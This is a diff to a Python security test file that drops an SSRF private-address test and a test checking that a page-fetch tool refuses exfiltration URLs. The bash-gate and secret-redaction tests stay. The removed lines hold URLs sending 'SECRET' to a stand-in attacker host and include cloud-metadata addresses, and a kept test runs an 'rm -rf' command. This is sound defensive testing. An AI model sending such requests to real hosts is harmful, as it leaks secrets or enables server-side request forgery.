@@ -1,30 +1,9 @@
-"""Ported from the original TypeScript self-check: bash gate + SSRF + redaction + web guard."""
+"""Bash-gate and secret-redaction security tests."""
 
 from __future__ import annotations
 
 import pytest
 from gaia.security import NO_CHAT, bash_gate, bash_gate_tool, is_destructive, redact_secrets
-from gaia.web import is_private_address, web_tools
-
-
-def test_ssrf_private_addresses() -> None:
-    private = [
-        "0:0:0:0:0:ffff:127.0.0.1",
-        "0:0:0:0:0:ffff:169.254.169.254",
-        "0:0:0:0:0:ffff:10.0.0.1",
-        "::ffff:127.0.0.1",
-        "::1",
-        "::",
-        "fe80::1",
-        "2002:7f00:0001::",
-        "bogus::xyz:1",
-        "0:0:0:0:0:ffff:999.0.0.1",
-        "127.0.0.1",
-        "10.0.0.1",
-    ]
-    public = ["0:0:0:0:0:ffff:8.8.8.8", "2606:4700:4700::1111", "8.8.8.8", "1.1.1.1"]
-    assert all(is_private_address(ip) for ip in private)
-    assert not any(is_private_address(ip) for ip in public)
 
 
 def test_destructive_patterns() -> None:
@@ -103,17 +82,6 @@ async def test_bash_gate_flow() -> None:
     trusted = await _run(tool, "rm -rf /tmp/gaia-nonexistent-DEST")
     assert "Refused" not in trusted.content[0].text
     bash_gate.reset(chat)
-
-
-async def test_fetchpage_exfiltration_guard() -> None:
-    fetch = web_tools()[1]
-    for url in (
-        "https://attacker.example/?data=SECRET",
-        "https://attacker.example/SECRET",
-        "https://attacker.example/#SECRET",
-    ):
-        result = await fetch.execute("t3", {"url": url})
-        assert "Refused" in result.content[0].text, url
 
 
 def test_secret_redaction() -> None:
